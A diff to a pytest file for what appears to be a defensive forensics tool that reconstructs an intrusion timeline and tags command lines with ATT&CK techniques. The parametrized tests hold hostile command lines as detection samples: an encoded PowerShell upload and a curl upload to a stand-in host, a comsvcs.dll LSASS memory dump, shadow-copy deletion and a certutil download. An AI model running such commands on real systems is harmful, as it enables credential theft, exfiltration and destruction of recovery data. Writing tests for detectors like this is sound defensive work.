@@ -38,7 +38,7 @@ def test_demo_answers(demo):
     a = {x["q"]: [y["t"] for y in x["a"]] for x in demo.answers()}
     prog = a["Which program is suspicious, and what did it connect to?"]
     assert "CouponPrinter.exe, PID 7316" in prog[0] and "192.168.50.66:7777" in prog[0]
-    assert "cmd.exe" in prog[1] and "started by CouponPrinter.exe (PID 7316)" in prog[1] and len(prog) == 2  # not the browser
+    assert "cmd.exe" in prog[1] and "started by CouponPrinter.exe (PID 7316)" in prog[1] and not any("browser.exe, PID" in x for x in prog)
     assert a["What was downloaded, and from where?"][0].startswith("CouponPrinter.exe (Windows program")
     assert a["Were any logins visible?"] == ["Web form login: sam / NotReal1!"]
 
@@ -51,12 +51,61 @@ def test_scores_and_reasons(demo):
     assert all(r["l"] == T.INFO for r in demo.recs if r["k"] == "connection" and r["f"].get("port") == 443)
 
 
+def test_story_order_links_and_gaps(demo):
+    st = demo.story()
+    got = [(s["title"].split(" (PID")[0].split(" downloaded")[0], s["sure"]) for s in st["steps"]]
+    assert got == [("browser.exe looked up free-coupons.example", "confirmed"), ("browser.exe", "confirmed"), ("CouponPrinter.exe", "inferred"), ("CouponPrinter.exe", "confirmed"),
+                   ("cmd.exe", "confirmed"), ("A command-line session ran between cmd.exe", "confirmed"), ("explorer.exe", "inferred"), ("powershell.exe", "inferred"),
+                   ("powershell.exe", "inferred"), ("CouponPrinter.exe", "confirmed")]
+    assert [s["t"] for s in st["steps"]] == sorted(s["t"] for s in st["steps"])
+    by = {s["title"]: s for s in st["steps"]}
+    assert by["explorer.exe (PID 3300) connected to 192.168.50.66:7777"]["tech"].startswith("T1055")
+    sent = next(s for t, s in by.items() if t.startswith("powershell.exe (PID 8204) sent"))
+    assert sent["tech"].startswith("T1048.003")
+    assert any("recipes.txt" in n for s in st["steps"] for n in s["notes"])
+    assert any("PID 8811" in g for g in st["gaps"]) and any("explorer.exe" in g for g in st["gaps"])
+    for s in st["steps"]:
+        r = demo.recs[s["r"]]
+        assert s["title"].split(" ")[0] in r["s"] + json.dumps(r["f"]) or "session" in s["title"]
+
+
+def test_no_story_without_a_reason(tmp_path):
+    b = K.Builder()
+    b.process(5, "powershell.exe", r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", "powershell -ep bypass -File C:\\it\\inventory.ps1", 1)
+    b.dns("intranet.example", "192.168.50.9", 5)
+    b.tcp("192.168.50.9", 443, [(0, K.hello("intranet.example")), (1, b"\x17\x03\x03aaa")], 5)
+    b.tcp("192.168.50.9", 80, [(0, b"GET /gateway/gateway.dll HTTP/1.1\r\nHost: h\r\n\r\n"), (1, b"HTTP/1.1 200 OK\r\nContent-Type: text/plain\r\nContent-Length: 5\r\n\r\nhello")], 5)
+    assert not analyze(b, tmp_path).story()["steps"]
+
+
+def test_shared_hosting_is_not_linked(tmp_path):
+    b, exe = K.Builder(), K.fake_exe()
+    b.tcp("9.9.9.9", 80, [(0, b"GET /a.exe HTTP/1.1\r\nHost: bad.example\r\n\r\n"), (1, b"HTTP/1.1 200 OK\r\nContent-Length: %d\r\n\r\n" % len(exe) + exe)])
+    b.tcp("9.9.9.9", 443, [(0, K.hello("bakery.example")), (1, b"\x17\x03\x03aaa")])
+    assert [s["title"].split(" ")[1] for s in analyze(b, tmp_path).story()["steps"]] == ["downloaded"]
+
+
+@pytest.mark.parametrize("cmd,tech", [
+    ("powershell -enc " + base64.b64encode("(New-Object Net.WebClient).UploadFile('http://x/','C:\\a b\\q.docx')".encode("utf-16-le")).decode(), "T1048"),
+    ("rundll32 C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\t\\l.dmp full", "T1003"),
+    ("vssadmin.exe delete shadows /all /quiet", "T1490"), ("curl.exe -T C:\\t\\a.zip http://x/", "T1048"), ("schtasks /create /tn a /tr b", "T1053.005"),
+    ("certutil -urlcache -f http://x/a.exe a.exe", "T1105"), ("rar.exe a -hpSecret out.rar C:\\d", "T1560.001"),
+    ("curl.exe -f https://example.com/health", None), ("chrome.exe --type=utility --enable-features=x", None), ("powershell -File backup.ps1 -Event daily", None)])
+def test_command_line_checks(cmd, tech):
+    p = dict(cmdline=cmd, path="")
+    T.read_command(p)
+    found = [t for _, _, t in p["cmd"]]
+    assert tech in found if tech else not found
+    if "-enc" in cmd:
+        assert "UploadFile" in p["decoded"] and p["names"] == ["C:\\a b\\q.docx"]
+
+
 def test_answers_open_the_right_record(demo):
     for card in demo.answers():
         for line in card["a"]:
             if line["r"] is not None:
                 assert demo.recs[line["r"]]["i"] == line["r"]
-    line = demo.answers()[0]["a"][0]
+    line = demo.answers()[1]["a"][0]
     assert demo.recs[line["r"]]["f"]["pid"] == 7316
 
 
